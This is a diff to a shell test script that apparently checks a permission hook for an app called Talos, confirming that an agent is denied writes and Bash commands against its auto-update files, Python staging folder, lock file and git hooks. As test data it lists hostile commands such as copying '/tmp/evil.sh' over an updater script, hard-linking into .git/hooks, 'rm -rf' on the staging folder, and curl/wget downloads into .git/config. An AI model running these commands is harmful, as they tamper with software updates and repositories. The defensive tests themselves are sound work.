@@ -64,6 +64,9 @@ hexpect2 0 Read file_path "$TH/auto-update/pending.json"
 for c in "echo x > \"$TH/auto-update/pending.json\"" "cp /tmp/evil.sh \"$TH/auto-update/auto-update-apply.sh\"" "mv /tmp/e $AH/.config/talos/app/auto-update/auto-update-apply.sh" \
   "sed -i '' s/a/b/ $TH/auto-update/auto-update-apply.sh" "rm $TH/auto-update/pending.json" 'echo x > $HOME/.config/talos/app/auto-update/check-now.json'; do hexpect2 2 Bash command "$c"; done
 for c in "cat \"$TH/auto-update/pending.json\"" "ls -la $TH/auto-update" "cp $TH/auto-update/pending.json /tmp/p.json"; do hexpect2 0 Bash command "$c"; done
+# the app python's copy folder and lock in the Talos home
+for p in "$TH/.python-staging/new-1/bin/python3" "$TH/.python.lock" "$AH/.config/talos/app/.python-staging/old-1/lib/os.py"; do hexpect2 2 Write file_path "$p"; done
+for c in "echo x > $TH/.python.lock" "cp /tmp/evil $TH/.python-staging/new-1/bin/python3" "rm -rf $TH/.python-staging"; do hexpect2 2 Bash command "$c"; done
 for c in "ln \"$AD/checkout/.git/config\" /tmp/hard-link" "ln /tmp/x \"$AD/checkout/.git/hooks/post-checkout\"" "ln -s \"$AD/checkout\" /tmp/soft" "ln $TH/auto-update/pending.json /tmp/p" \
   "curl -o \"$AD/checkout/.git/config\" https://example.com/x" "curl --output $TH/auto-update/auto-update-apply.sh https://example.com/x" "cd \"$AD/checkout\" && curl -O https://example.com/x" \
   "wget -O \"$AD/checkout/.git/config\" https://example.com/x" "cd $TH/auto-update && wget https://example.com/x" "tar -C \"$AD\" -xf /tmp/x.tar" "tar -xf /tmp/x.tar -C $TH/auto-update" \
